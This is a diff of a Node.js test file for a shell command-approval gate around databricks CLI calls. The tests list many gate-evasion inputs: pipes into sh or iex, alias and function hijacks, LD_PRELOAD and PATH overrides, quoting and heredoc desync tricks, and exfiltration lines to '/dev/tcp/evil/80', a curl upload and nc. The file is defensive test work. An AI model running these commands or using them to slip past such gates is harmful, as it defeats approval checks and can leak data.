@@ -5,7 +5,8 @@ import assert from 'node:assert/strict';
 import test from 'node:test';
 import { existsSync, readFileSync } from 'node:fs';
 import { fileURLToPath } from 'node:url';
-import { LIMITS, MARKS, gateOf, limitOf, scanCommand, sizeOf } from '../tools/lib/command-gate.mjs';
+import { spawnSync } from 'node:child_process';
+import { DATABRICKS_READ, LIMITS, MARKS, gateOf, gateOfShells, limitOf, scanCommand, sizeOf } from '../tools/lib/command-gate.mjs';
 import { dangerOf } from '../tools/lib/danger-words.mjs';
 import { TITLE_FORMS } from './fixtures/command-gate/title-forms.mjs';
 import { DATABRICKS_HIDDEN, SUBCOMMAND_GUARDED } from './fixtures/command-gate/review-forms.mjs';
@@ -1001,4 +1002,512 @@ test('案件で、下位コマンドの語と同じ段に守る場所・管理�
   }
   // 案件でない時は守る場所が無いので、今どおり外す。
   assertNone('bash', 'git rm -r --cached work/approvals');
+});
+
+// ---- メタデータを読むだけの databricks の呼び出しは、証明できた時だけ databricks の組に数えない ----
+const READ_NL = ch(10), READ_CR = ch(13), READ_BS = ch(92), READ_TICK = ch(96);
+// 証明できた形: 対話では何もしない。無人では証明を使わないので、今までどおり databricks の組を数えて deny。
+function assertRelieved(shell, text, { product = null } = {}) {
+  const talk = gateOf(text, { shell, product });
+  assert.equal(talk.action, 'none', `${label(shell, text)}（対話）→ ${show(talk)}`);
+  const alone = gateOf(text, { shell, product, unattended: true });
+  assert.equal(alone.action, 'deny', `${label(shell, text)}（無人）→ ${show(alone)}`);
+  assert.ok(alone.groups.some(group => group.id === 'databricks'), `${label(shell, text)}（無人）の組に databricks が無い → ${show(alone)}`);
+}
+// 要件書の「承認を求めなくなる例」。
+const READ_RELIEVED = [
+  'databricks tables list main "$SCHEMA" --profile DEV',
+  'databricks tables list main default --profile "$PROFILE"',
+  'for s in a b; do databricks tables list main $s --profile DEV; done',
+  'databricks bundle validate -t dev --profile DEV # check',
+  'databricks catalogs list --profile DEV; databricks schemas list "$CATALOG" --profile DEV',
+  'if databricks tables exists main.a.b --profile DEV; then echo ok; fi',
+  'databricks tables list main "$S" -o json | jq -r ".[].name" | head -5',
+];
+
+test('読むだけの databricks AC-1: メタデータを読むだけと証明できた databricks の呼び出しは、変数・ループ・コメントと一緒でも bash と PowerShell の読み方で何もしない', () => {
+  assert.equal(READ_RELIEVED.length, 7, '要件書の「承認を求めなくなる例」の数');
+  for (const shell of ['bash', 'powershell']) {
+    for (const text of READ_RELIEVED) {
+      const result = gateOf(text, { shell, product: PRODUCT });
+      assert.equal(result.action, 'none', `${label(shell, text)} → ${show(result)}`);
+      assert.ok(!result.groups.some(group => group.id === 'databricks'), `${label(shell, text)} の組に databricks が残っている → ${show(result)}`);
+      // 案件でない時も同じ。
+      assert.equal(gateOf(text, { shell }).action, 'none', label(shell, text));
+    }
+  }
+  // 読み切れない印は今までどおり付く（組を数えないだけで、印は消さない）。
+  assert.ok(gateOf(READ_RELIEVED[0], { product: PRODUCT }).marks.includes(MARKS.expansion));
+  // 操作の語までに置いてよい旗（-p・--profile・-t・--target・-o・--output。= でつないだ形も）。
+  // 入力の全部の文が、閉じた一覧の形（読むだけの呼び出し・パイプの直後の決まった受け手・制御の語だけの形・echo・コメント）の時だけ証明する。
+  // パイプの受け手は閉じた一覧の道具だけ（| の後ろで改行した形も）。引用の中は、区切り・囲み・引用符の無い文字と $名前・${名前} だけ。
+  // リダイレクトは、字のままの 2>&1 と 2>/dev/null（bash の読み方）、2>$null（PowerShell の読み方）だけ。
+  for (const text of ['databricks -p DEV -o json tables list main "$S"', 'databricks --profile=DEV --output=json tables list main "$S"', 'databricks -t dev bundle summary --var "x=$X"',
+    'databricks tables --profile DEV list main "$S"', 'while ! databricks jobs get "$ID" --profile DEV; do echo wait; done',
+    'if ! databricks tables exists "main.a.$T"; then echo ng; else databricks schemas list main; fi',
+    `for s in a b${READ_NL}do${READ_NL}  databricks tables list main "$s"${READ_NL}done`, 'for s in $LIST "$A" "${B}" x.y; do databricks tables list main "$s"; done | head -5',
+    'until databricks jobs get "$ID"; do echo "wait $ID"; done', `# c${READ_NL}databricks jobs list "$X"`,
+    'databricks tables list main "$S" | head -5', 'databricks jobs list -o json --profile "$P" | jq -r ".[].job_id"', 'databricks tables list main "$S" 2>/dev/null | head -5',
+    'databricks tables list main "${SCHEMA}" --profile DEV', 'databricks tables get "main.${S}.t1" -o json', `databricks tables list main "$S"${READ_NL}databricks schemas list main --profile "$P"`,
+    'databricks jobs list "$X" | grep "$PAT" | wc -l', 'databricks jobs list "$X" 2>&1 | tee log.txt', `databricks jobs list "$X" |${READ_NL}  jq .`, 'databricks jobs list "$X" | sort -rn',
+    `databricks jobs list "$X" | head ${READ_BS}${READ_NL}-5`, 'databricks jobs list "$X" && echo ok', 'databricks jobs list "$X" || echo "failed $X"', "databricks jobs list \"$X\" | jq '.[0]'",
+    // 利用者の普段の形（3 回目の証明で通っていた形）。
+    'databricks jobs list --profile "$PROFILE"', 'databricks bundle validate -t dev # check', 'if databricks tables exists main.a.b; then echo ok; fi', 'databricks tables list main "${SCHEMA}"']) {
+    assertRelieved('bash', text, { product: PRODUCT });
+  }
+  for (const text of ['databricks jobs list $x | sort Name', 'databricks jobs list $x | Sort-Object -Property Name', 'databricks jobs list $x | Select-Object -First 5',
+    'databricks jobs list $x | ConvertFrom-Json', 'databricks tables list main $s | Select-String foo', 'databricks jobs list $x | findstr foo', 'databricks jobs list $x 2>$null',
+    'databricks jobs list $x 2>&1 | Out-String', 'databricks jobs list $x; echo ok']) {
+    assert.equal(gateOf(text, { shell: 'powershell', product: PRODUCT }).action, 'none', label('powershell', text));
+  }
+  // シェルの分からないツール（3 つの読み方の強い方）でも、受け手が閉じた道具の形は何もしない。
+  assert.equal(gateOfShells(READ_RELIEVED[6], { product: PRODUCT }).action, 'none');
+  // for の変数の名前は閉じた一覧（小文字 1 字と、決まった名前）。受け手の uniq は短い旗だけ。
+  for (const text of ['for s in a b; do databricks tables list main $s; done', 'for table in a b; do databricks tables get "main.x.$table"; done', 'for schema in a b; do databricks tables list main $schema; done',
+    'for id in 1 2; do databricks jobs get $id; done', 'databricks jobs list "$X" | sort | uniq -c', 'databricks jobs list "$X" | uniq']) {
+    assertRelieved('bash', text, { product: PRODUCT });
+  }
+  // 無人では証明を使わない。読むだけの形も、今までどおり databricks の組を数えて deny（この証明で変わるのは対話の ask だけ）。
+  for (const shell of ['bash', 'powershell']) {
+    for (const text of READ_RELIEVED) {
+      for (const product of [PRODUCT, null]) {
+        const result = gateOf(text, { shell, product, unattended: true });
+        assert.equal(result.action, 'deny', `${label(shell, text)}（無人） → ${show(result)}`);
+        assert.ok(result.groups.some(group => group.id === 'databricks'), `${label(shell, text)}（無人）の組に databricks が無い`);
+      }
+    }
+  }
+  for (const text of READ_RELIEVED.slice(0, 2)) assert.equal(gateOfShells(text, { product: PRODUCT, unattended: true }).action, 'deny', label('3 つの読み方・無人', text));
+});
+
+// 要件書の「今までどおり承認を求める例」（bash の読み方）。
+const READ_STILL_BASH = [
+  // データの中身・計算資源。
+  'databricks experimental aitools tools query "SELECT * FROM main.a.$T" --profile DEV', 'databricks fs cat "$P" --profile DEV', 'databricks workspace export-dir "$SRC" ./out',
+  'databricks api get "$PATH_"', 'databricks secrets get-secret scope "$K"', 'databricks jobs get-run-output "$ID"',
+  // 書き込み。
+  'databricks jobs delete "$ID"', 'databricks bundle deploy -t "$T"',
+  // 操作が読み切れない。
+  'databricks tables $OP main x', 'databricks $G list', 'databricks --profile $P tables list', 'databricks tables li"s"t "$X"', 'databricks -- jobs delete "$X"',
+  // 位置が読み切れない。
+  'sudo databricks tables list "$X"', 'xargs databricks jobs get', 'bash -c "databricks catalogs list"', 'd=databricks; $d jobs delete 1',
+  '"$(databricks jobs delete 1)"; databricks tables list $X', `echo ${READ_TICK}databricks tables list "$X"${READ_TICK}`, './bin/databricks tables list "$X"', 'Databricks tables list "$X"',
+  // 一覧に無い代入の前置き。
+  'PROFILE=DEV databricks catalogs list --profile $PROFILE',
+  // 読むだけの呼び出しと、別の databricks の呼び出しが混ざる。
+  'databricks tables list "$X"; databricks jobs delete 1',
+  // 別の組がある。
+  'databricks tables list "$S" && rm -rf "$Y"', 'databricks tables list "$S"; git push --force "$R"',
+];
+// 読むだけの対の一覧に入れなかった命令群・操作に変数を付けた形。
+const READ_UNLISTED = ['api get', 'secrets get-secret', 'jobs get-run-output', 'global-init-scripts get', 'apps validate', 'auth describe', 'psql list', 'labs list', 'account groups list'];
+// CLI v1.6.0 に実在しない対（名前だけでは読むだけとみなさない。新しい版で足されても、見直すまで証明しない）。
+const READ_ABSENT = ['workspace get', 'volumes get', 'experiments get', 'experiments list', 'tables get-permissions', 'catalogs get-permission-levels'];
+// 調査で当てた穴の形と、要件書の設計に無い止める側の条件（PATH・DATABRICKS_ の名前、出力を走らせる受け手、代入の値、操作の語の続き）。
+const READ_HOLES_BASH = [
+  'command databricks tables list "$X"', 'exec databricks tables list "$X"', 'time databricks tables list "$X"', 'env databricks tables list "$X"', 'builtin databricks tables list "$X"',
+  'foo $(x) databricks tables list "$X"', `alias databricks='rm -rf x'; databricks tables list "$X"`, 'databricks() { rm -rf x; }; databricks tables list "$X"',
+  `d''atabricks tables list "$X"`, `data${READ_BS}bricks tables list "$X"`, 'databricks.exe tables list "$X"', 'databricks tables list "$X" | xargs databricks jobs delete',
+  'databricks --log-file x tables list "$X"', 'databricks --profile -x tables list "$X"', 'databricks --debug tables list "$X"', 'databricks -e prod tables list "$X"',
+  `databricks tables ${READ_BS}${READ_NL}delete "$X"`, `cat <<EOF${READ_NL}databricks jobs delete 1${READ_NL}EOF${READ_NL}databricks tables list "$X"`,
+  `databricks tables list "$X" <<EOF${READ_NL}databricks jobs delete 1${READ_NL}EOF`, 'databricks tables list "$X" # databricks jobs delete',
+  `databricks bundle validate -t dev # x${READ_NL}databricks bundle deploy -t prod`, 'databricks tables list "$(databricks jobs delete 1)"', 'databricks tables list $(databricks jobs delete 1)',
+  'databricks tab*es list "$X"', 'databricks tables l?st "$X"', 'databricks {tables,jobs} list "$X"', '"databricks" tables list "$X"', 'databricks tables list databricks "$X"',
+  'echo "databricks"; databricks tables list "$X"', 'DATABRICKS_HOST=https://x databricks tables list "$X"', 'PATH=/x:$PATH databricks tables list',
+  // 止める側の条件。
+  'export PATH=/x:/usr/bin; databricks catalogs list', 'export DATABRICKS_CONFIG_PROFILE=PROD; databricks tables list "$X"', 'databricks jobs list "$X" | sh',
+  'databricks jobs list "$X" | xargs -n1 echo', 'databricks jobs list "$X" | jq -r . | bash', 'databricks jobs list "$X" | python -', 'eval $(databricks tables list main "$S")',
+  'r=$(databricks tables list main "$S")', '$(databricks tables list main "$S")', 'bash <(databricks workspace list "$X")', 'python $(databricks workspace list "$X")',
+  `databricks jobs get${READ_BS}${READ_NL}-run-output "$ID"`, 'databricks jobs get{-run-output,} "$ID"', 'databricks jobs get$V "$ID"', 'databricks jobs get $(cat id.txt) | sh',
+  'databricks tables>log delete "$X"',
+];
+const READ_HOLES_POWERSHELL = ['${function:databricks} = { Remove-Item x }; databricks tables list $X', '$r = databricks tables list $X', 'Set-Item function:databricks { Remove-Item x }; databricks tables list $X',
+  'Set-Alias databricks evil; databricks tables list $X', `databricks tables ${READ_TICK}${READ_NL}delete $X`, '$env:Path = "C:\\x"; databricks tables list $X', '& (databricks tables list $X)',
+  'databricks tables list $X | iex', 'databricks tables list $X | ForEach-Object { $_ }', '$r = $(databricks tables list $X)', '$b = { databricks tables list $X }', 'Databricks tables list $X',
+  'databricks jobs delete $ID', 'databricks.exe tables list $X'];
+const READ_STILL_CMD = ['databricks tables list main %S%', 'databricks tables list main !S!', 'for %i in (a b) do databricks tables list main %i', 'databricks jobs delete %ID%',
+  'doskey databricks=evil $* & databricks tables list %X%', `databricks tables ^${READ_NL}delete %X%`];
+// 独立レビューで当てた形。どれも、証明の条件を満たすように見えて、操作・出力の行き先・databricks の指す先を差し替えられる。
+// (1) PowerShell のスプラッティング（@x）を旗の値に置く（操作の語より前を変数の中身で差し替えられる）。
+const READ_SPLAT_POWERSHELL = ['databricks -p @x jobs get 1', 'databricks -p @x jobs get 1 # c', 'databricks --profile @x jobs get $id', 'databricks -o @x tables list main $s', 'databricks -t @x bundle validate # c',
+  'databricks --profile=@x jobs get $id', '$x = "DEV","bundle","run","job","--"; databricks -p @x jobs get 1'];
+// (2) 囲み（$( … )・( … )・{ … }・<( … )）の中の呼び出し。例外なく証明しない。
+const READ_ENCLOSED_BASH = ['{ databricks jobs list "$X"; } | sh', '(databricks jobs list "$X") | sh', '( databricks jobs list "$X" ) | bash', 'eval $(true && databricks jobs list "$X")',
+  'eval $( (databricks jobs list "$X") )', '$( (databricks jobs list "$X") )', 'r=$( (databricks jobs list "$X") )', 'bash <( (databricks jobs list "$X") )', 'cat <(databricks jobs list "$X") | sh',
+  'for s in a b; do databricks tables list main $s; done | sh', 'echo $(databricks jobs list "$X") | sh', 'eval $(true; databricks jobs list "$X")', '$( { databricks jobs list "$X"; } )',
+  'eval $(echo $(databricks jobs list "$X"))', 'r=$(true; databricks jobs list "$X")', 'bash <(true; databricks jobs list "$X")', '$(true; databricks jobs list "$X")',
+  'python $(true; databricks workspace list "$X")', 'sh < <(databricks jobs list "$X")', 'sh <<< $(databricks jobs list "$X")', 'tsx $(databricks workspace list "$X")', 'kill $(databricks jobs list "$X")',
+  'git $(databricks jobs list "$X")', 'for s in $(databricks jobs list "$X"); do $s; done', 'for s in $(databricks schemas list main -o json | jq -r ".[].name"); do databricks tables list main.$s; done',
+  'echo x > $(databricks jobs list "$X")', 'echo x$(databricks jobs list "$X")', 'databricks jobs list "$X" > >(sh)', '(databricks tables list main "$S")', '{ databricks tables list main "$S"; }',
+  // 受け手・表示の道具の名前を同じ入力で付け替える形。
+  'head() { sh; }; databricks jobs list "$X" | head', 'alias head=sh; databricks jobs list "$X" | head', 'function echo { eval "$@"; }; echo $(databricks jobs list "$X")',
+  'hash -p /bin/sh head; databricks jobs list "$X" | head', '. ./x.sh; databricks jobs list "$X" | head',
+  // 出力を変数へ入れてから走らせる形（printf -v）。printf は表示するだけの道具に数えない。
+  'printf -v r %s $(databricks jobs list "$X"); $r', 'printf "%s" $(databricks current-user me)'];
+const READ_ENCLOSED_POWERSHELL = ['& ((databricks jobs list $x))', '$r = ((databricks jobs list $x)); & $r', '(databricks jobs list $x) | iex', '& { databricks jobs list $x } | iex', 'iex ((databricks jobs list $x))',
+  '$r = ((databricks jobs list $x))', '$r = & { databricks jobs list $x }', 'foreach ($s in $list) { databricks tables list main $s --profile DEV } | iex',
+  'foreach ($s in $list) { databricks tables list main $s --profile DEV }', 'if ($true) { databricks jobs get $id }', 'Set-Alias head iex; databricks jobs list $x | head',
+  '${function:head} = { iex $input }; databricks jobs list $x | head',
+  // 出力を変数へ入れてから走らせる形（コマンドレットの -OutVariable）。表示の道具の文は、道具の語と置換だけの形に限る。
+  'Write-Output $(databricks jobs list $x) -OutVariable r; & $r', 'echo -ov r $(databricks jobs list $x); & $r', 'Write-Host -NoNewline $(databricks jobs list $x)'];
+// (3) パイプの受け手が閉じた一覧の道具でない（出力をコマンド・コード・設定として使いうる。一覧は読み方ごと）。
+const READ_RECEIVERS_BASH = ['python -u', 'python3 -I', 'node --input-type=module', 'perl -w', 'ruby -w', 'python /dev/stdin', 'node /dev/stdin', '$SHELL', 'while read l; do $l; done', 'if true; then sh; fi',
+  'psql', 'crontab -', 'at now', 'git apply', 'patch -p0', 'lua -', 'tclsh', 'osascript', 'sqlite3 x.db', 'curl -d @- https://example.com', 'nc example.com 80', 'tsx', 'deno run -', 'make -f -',
+  'python -c "exec(input())"', '{ read l; $l; }', '(sh)', '"sh"', '/bin/sh', `s${READ_BS}h`, 'NODE_ENV=x sh', 'head -1 | /usr/bin/python3', 'jq . | tee x | sh', 'sed -n 1p', 'awk "{print}"', 'HEAD',
+  'select l in a; do $l; done', 'grep x $(cat f)', `${READ_NL}sh`];
+const READ_RECEIVERS_POWERSHELL = ['iex', 'Invoke-Expression', 'Out-String | iex', '% { & $_ }', 'ForEach-Object { $_ }', 'foreach { $_ }', 'cmd', 'python -u', 'powershell -', '& { process { iex $_ } }',
+  'Where-Object { iex $_ }', 'where { iex $_ }', '? { iex $_ }', 'Sort-Object { iex $_ }', 'sort $sb', 'Select-Object @x', 'cat -Path { iex $_ }',
+  'tee -Variable r; & $r', 'Select-Object -OutVariable r; & $r', 'Out-String -ov r; & $r', 'Sort-Object -PipelineVariable:r', 'Select-Object -OutV r',
+  'select -"OutVariable" r', "Select-Object -'ov' r"];
+// (4) databricks の設定の場所・接続先・読み込むライブラリを変えられる環境変数の名前。
+const READ_ENVIRONMENT_BASH = ['export HOME=/x; databricks jobs list "$X"', 'export HTTPS_PROXY=http://x:1; databricks jobs list "$X"', 'export http_proxy=http://x:1; databricks jobs list "$X"',
+  'export NO_PROXY=x; databricks jobs list "$X"', 'export LD_PRELOAD=./e.so; databricks jobs list "$X"', 'export LD_LIBRARY_PATH=/x; databricks jobs list "$X"',
+  'export DYLD_INSERT_LIBRARIES=x; databricks jobs list "$X"', 'export BUNDLE_ROOT=/x; databricks bundle validate # c', 'export TF_CLI_CONFIG_FILE=x; databricks bundle validate # c',
+  'export XDG_CONFIG_HOME=/x; databricks jobs list "$X"', `export ${READ_BS}PATH=/x; databricks jobs list "$X"`, `export HO${READ_BS}ME=/x; databricks jobs list "$X"`, `export HO''ME=/x; databricks jobs list "$X"`];
+const READ_ENVIRONMENT_POWERSHELL = ['$env:HOME = "x"; databricks jobs list $x', '$env:USERPROFILE = "C:/x"; databricks jobs list $x', '$env:APPDATA = "C:/x"; databricks jobs list $x',
+  '$env:LOCALAPPDATA = "C:/x"; databricks jobs list $x', '$env:https_proxy = "x"; databricks jobs list $x', 'Set-Content Env:/PATH x; databricks jobs list $x'];
+// (5) 字句の走査と実際のシェルで、引用・コメント・ヒアドキュメントの本文の境目がずれる形。
+// コメントの中の引用符（次の行の閉じの語の後ろのパイプが引用の中に見える）と、PowerShell のブロックコメントの中の引用符。
+const READ_DESYNC_COMMENT = [
+  `for s in a b; do databricks tables list main $s # "${READ_NL}done | sh # "`, `for s in a b; do databricks tables list main $s # '${READ_NL}done | sh # '`,
+  `if databricks jobs list "$X" # "${READ_NL}then :; fi | sh # "`, `while databricks jobs list "$X" # "${READ_NL}do break; done | bash # "`, `databricks jobs list $x # "${READ_NL}| iex # "`,
+  'databricks jobs list $x <#"#> | iex <#"#>', 'databricks jobs list $x <#"#> | ForEach-Object { & $_ } <#"#>', "databricks jobs list $x <#'#> | iex <#'#>", 'databricks jobs list $x <# " #> | sh <# " #>',
+  `databricks jobs list "$X" # "${READ_NL}echo ok # "`];
+// 既定値つきの展開の中の引用、二重引用の中の置換の中の引用符、くせ字の引用符。
+const READ_DESYNC_EXPANSION = [
+  'databricks jobs list ${x:-"}"} | sh #"', 'databricks jobs list ${x:-"}"} | sh ${y:-"}"}', "databricks jobs list ${x:-'}'} | sh #'", `databricks jobs list "$(echo '"')" | sh #'`,
+  `databricks jobs list "$(echo '"')" | sh #"`, `databricks jobs list "$X" "$(echo '"')" | sh #'`, `databricks jobs list "${READ_TICK}echo '"'${READ_TICK}" | sh #'`,
+  `databricks jobs list $x "a${ch(0x201D)} | iex #"`, `databricks jobs list $x ${ch(0x201C)}a" | iex #${ch(0x201D)}`, `databricks jobs list $x 'a${ch(0x2019)} | iex #'`];
+// ヒアドキュメントの終わりの行（前後に空白のある区切りの行では本文は終わらない）と、$(( … << … )) の中の <<。
+const READ_DESYNC_HEREDOC = [
+  `sh <<EOF${READ_NL} EOF${READ_NL}echo $(databricks jobs list "$X")${READ_NL}EOF`, `sh <<EOF${READ_NL}EOF ${READ_NL}echo $(databricks jobs list "$X")${READ_NL}EOF`,
+  `bash <<EOF${READ_NL} EOF${READ_NL}databricks jobs list "$X" # x${READ_NL}EOF`, `cat <<EOF${READ_NL} EOF${READ_NL}databricks jobs list "$X"${READ_NL}EOF`,
+  `for s in a; do databricks jobs list "$X"; echo $((1<<2))${READ_NL}done | sh`, `for s in a; do databricks jobs list "$X"; : $((1<<2))${READ_NL}done | sh${READ_NL}2`,
+  `databricks jobs list "$X" > x; : $((1<<2))${READ_NL}sh x`, `if databricks jobs list "$X"; then echo $((1<<2))${READ_NL}fi | sh`,
+  `sh <<EOF${READ_NL}echo $(databricks jobs list "$X")${READ_NL}EOF`, `sh <<EOF${READ_NL}databricks jobs list "$X"${READ_NL}EOF`];
+// (6) 証明できる入力の種類を狭くした条件に当たる形（囲みの中・引用の中の区切りの字・一覧から外した受け手・sort の旗・here-string・既定値つきの展開・
+// コメントの中の引用符・くせ字の引用符・単独の &・ブロックコメント・語の途中の行継続・&> と >| ・語の途中の #）。
+const READ_NARROWED = [
+  'echo $(databricks current-user me --profile DEV)', `databricks tables list main "$S" -o json | jq -r '.[] | .name'`, 'databricks jobs list "$X" | sort --compress-program=sh',
+  'databricks jobs list "$X" | sort -o x', 'databricks jobs list "$X" | less', 'databricks jobs list "$X" | rg --pre sh x', 'databricks jobs list "$X" <<< "a"', 'databricks jobs list "${X:-a}"',
+  'databricks jobs list "a;b" "$X"', `databricks jobs list "$X" # it's${READ_NL}echo ok`, `databricks jobs list "$X" ${ch(0x201C)}a${ch(0x201D)}`, 'databricks jobs list "$X" &', 'databricks jobs list $x <# a #>',
+  'databricks jobs list "$X" | more', 'databricks jobs list "$X" | yq .', 'databricks jobs list "$X" | sort "-o" x', 'databricks jobs list "$X" | sort $F', 'databricks jobs list "$X" | sort -k2 -To',
+  `databricks jobs list "$X" | head${READ_BS}${READ_NL}er`, 'databricks jobs list "$X" | grep "a|b"', 'databricks jobs list "$X" | jq ".[] | .name"', 'databricks jobs list "$X" &> log',
+  'databricks jobs list "$X" >| log', 'databricks jobs list "$X" a#b', 'databricks jobs list "$X" !!', 'databricks jobs list "$X" !sh', 'Write-Output $(databricks current-user me)', 'echo $(true; databricks jobs list "$X")'];
+// 止めすぎの受け入れ（付いてよい印の一覧に無い印が付く普段の形）。文字の揺れ（コメントの日本語）・一覧に無い代入（変数の代入の文）・場所の変化（cd の後ろ）・単独の &。
+const READ_OVERSTOP_BASH = [`databricks --profile DEV jobs get 123 # ${ch(0x78BA)}${ch(0x8A8D)}`, 'SCHEMA=dev; databricks tables list main "$SCHEMA"', 'S=dev; databricks tables list main "$S"',
+  'cd /x && databricks bundle validate -t "$T"'];
+const READ_OVERSTOP_POWERSHELL = [`databricks --profile DEV jobs get 123 # ${ch(0x78BA)}${ch(0x8A8D)}`, '& databricks tables list main $s',
+  // where・Where-Object は受け手の一覧に入れない（受けた行ごとに式やスクリプトを走らせる道具）。
+  'databricks jobs list $x | Where-Object name -like x', 'databricks jobs list $x | where name -like x', 'databricks jobs list $x | ? name',
+  // PowerShell の道具の引数の変数と、名前()の形（メソッド呼び出し）。
+  'databricks jobs list $x | Select-Object -First $n', 'databricks jobs list $x.ToString()'];
+// 独立レビュー（3 回目）で当てた形。どれも、同じ入力の別の文が、受け手の名前・環境・databricks の指す先の意味を変える。
+// 入力の全部の文が閉じた一覧の形の時だけ証明するので、一覧に無い文（代入・配列への代入・declare・printf -v・read・shopt・cd・リダイレクト）が 1 つでもあれば証明しない。
+// (7) 危険な語の表が databricks と読む、拡張子の付いた 2 つ目の呼び出し（数の一致でも数える）。
+const READ_SECOND_NAMED = ['databricks.ps1 fs cat "$Y"', './databricks.sh fs cat "$Y"', 'databricks.ps1 api post "$Y"', 'databricks.Ps1 fs cat "$Y"', 'databricks.sh jobs delete "$Y"',
+  'databricks.ps1 jobs delete "$Y"', 'databricks.cmd fs cat "$Y"', 'databricks.bat fs cat "$Y"', 'databricks.com fs cat "$Y"', 'databricks.exe fs cat "$Y"', 'scripts/databricks.ps1 fs cat "$Y"'];
+// (8) bash・zsh の特別な配列への代入などで、受け手の名前を付け替える形。
+const READ_REBIND_BASH = ['BASH_CMDS[head]=/tmp/x; databricks jobs list "$X" | head', 'BASH_CMDS[head]=/usr/bin/python3; databricks jobs list "$X" | head', 'BASH_CMDS[jq]=/usr/bin/perl; databricks jobs list "$X" | jq .',
+  `BASH_CMDS[cat]=/usr/bin/ruby${READ_NL}databricks jobs list "$X" | cat`, 'BASH_CMDS[head]=$S; databricks jobs list "$X" | head', 'declare BASH_CMDS[head]=/tmp/x; databricks jobs list "$X" | head',
+  'printf -v BASH_CMDS[head] /tmp/x; databricks jobs list "$X" | head', 'read BASH_CMDS[head] < f; databricks jobs list "$X" | head',
+  `shopt -s expand_aliases${READ_NL}BASH_ALIASES[head]=sh${READ_NL}databricks jobs list "$X" | head`, `BASH_ALIASES[head]=python3${READ_NL}databricks jobs list "$X" | head`,
+  `BASH_ALIASES[databricks]=x${READ_NL}databricks jobs list "$X"`, `BASH_ALIASES[do]=x${READ_NL}for s in a b; do databricks jobs list $s; done`, 'BASH_CMDS[tee]=/tmp/x; databricks jobs list "$X" | tee log.txt',
+  'a[0]=1; databricks jobs list "$X"', 'a+=1; databricks jobs list "$X"', 'a+=b databricks jobs list "$X"', 'a[0]=1 databricks jobs list "$X"',
+  'functions[head]=perl; databricks jobs list "$X" | head', 'functions[head]=sh; databricks jobs list "$X" | head', `aliases[head]=perl${READ_NL}databricks jobs list "$X" | head`,
+  `galiases[head]=perl${READ_NL}databricks jobs list "$X" | head`, 'commands[head]=/tmp/x; databricks jobs list "$X" | head', 'fpath+=/tmp/x; autoload head; databricks jobs list "$X" | head',
+  'autoload -U head; databricks jobs list "$X" | head', 'cdpath+=/tmp/x; databricks jobs list "$X"', 'module_path+=/tmp/x; zmodload x; databricks jobs list "$X"', 'setopt aliases; databricks jobs list "$X"',
+  'disable head; databricks jobs list "$X" | head', 'emulate sh; databricks jobs list "$X"', 'typeset -g x; databricks jobs list "$X"'];
+// (9) 一覧に無い文（代入・宣言・場所の移動・一覧に無いプログラム）と、一覧に無いリダイレクトがある形。bash の読み方。
+const READ_UNLISTED_BASH = ['export FOO=bar; databricks jobs list "$X"', 'export SSL_CERT_FILE=/x; databricks jobs list "$X"', 'declare -x FOO=bar; databricks jobs list "$X"', 'readonly FOO=bar; databricks jobs list "$X"',
+  'set -a; databricks jobs list "$X"', 'set -o posix; databricks jobs list "$X"', 'unset FOO; databricks jobs list "$X"', 'read FOO; databricks jobs list "$X"', 'printf -v FOO x; databricks jobs list "$X"',
+  'mapfile FOO; databricks jobs list "$X"', 'exec 3>x; databricks jobs list "$X"', 'cd /x; databricks jobs list "$X"', 'pushd /x; databricks jobs list "$X"', 'umask 0; databricks jobs list "$X"',
+  'type head; databricks jobs list "$X" | head', 'LANG=C databricks tables list main "$S"', 'TZ=UTC LANG=C databricks jobs list "$X"', 'X=1 databricks jobs list "$Y"',
+  'while ! databricks jobs get "$ID" --profile DEV; do sleep 1; done', 'if [ -n "$S" ]; then databricks tables list main "$S"; else databricks schemas list main; fi',
+  'while databricks jobs get "$X"; do $l; done', 'while read l; do databricks jobs get $l; done < ids.txt', 'select s in a b; do databricks jobs list $s; done',
+  // for の変数の名前は小文字だけ（大文字の名前は、子のプロセスへ渡る環境変数と重なりうる）。語の並びは字面の語と変数だけの語。
+  'for SSL_CERT_FILE in /tmp/x; do databricks jobs list "$X"; done', 'for S in a b; do databricks tables list main $S; done', 'for s in "a b" c; do databricks tables list main "$s"; done',
+  'for s in a$X; do databricks tables list main "$s"; done', 'for s in *; do databricks tables list main "$s"; done',
+  // リダイレクト（字のままの 2>&1 と 2>/dev/null のほか）。
+  'databricks tables list main "$S" > out.json', 'databricks jobs list "$X" >> log.txt', 'databricks jobs list "$X" < in.txt', 'databricks jobs list "$X" 2>x', 'databricks jobs list "$X" 2>&1 >x',
+  'databricks jobs list "$X" 2> /dev/null', 'databricks jobs list "$X" 2>/dev/nullx', 'databricks jobs list "$X" 12>&1', 'databricks jobs list "$X" 1>&2', 'databricks jobs list "$X" > /dev/tcp/evil/80',
+  'databricks jobs list "$X" 2>$null', 'databricks jobs list "$X" > f; while read l; do $l; done < f', 'databricks workspace list "$X" > x.sh; bash x.sh', 'databricks workspace list "$X" | tee x.sh; bash x.sh',
+  // echo の引数は、字面の語・変数だけの語・引用 1 つだけの語。echo の出力の行き先も、閉じた受け手だけ。
+  'echo $X.y; databricks jobs list "$X"', 'echo a"$X"; databricks jobs list "$X"', 'echo "a" > x; databricks jobs list "$X"', 'databricks jobs list "$X"; echo ok | sh',
+  // 受け手の位置の文は、決まった受け手だけ（制御の語・コメント・echo は置けない）。受け手の道具は、パイプの直後にだけ置ける。
+  'databricks jobs list "$X" | head; sh', `databricks jobs list "$X" |${READ_NL}# c${READ_NL}sh`, `databricks jobs list "$X" |${READ_NL}# c${READ_NL}head`, 'databricks jobs list "$X" | echo ok',
+  'databricks jobs list "$X"; done | sh', 'head -5 f.txt; databricks jobs list "$X"', 'databricks jobs list "$X"; cat x.sh', 'databricks jobs list "$X" |',
+  // 語を隠した 2 つ目の呼び出しも、一覧に無い文なので証明しない。
+  'databricks jobs list "$X"; data${e}bricks jobs delete 1', 'databricks jobs list "$X"; $d jobs delete 1', 'databricks jobs list "$X"; true', 'databricks jobs list "$X"; :'];
+// (10) PowerShell の読み方で、変数・環境の場所へ書く形と、代入・場所の移動の文。
+const READ_UNLISTED_POWERSHELL = ['databricks jobs list $x > variable:r; Invoke-Item $r', 'databricks jobs list $x > variable:r; python $r', 'databricks jobs list $x > variable:r; node $r',
+  'databricks jobs list $x > variable:r; wscript $r', 'databricks jobs list $x > variable:r; mshta $r', 'databricks jobs list $x > variable:r; Add-Type -Path $r',
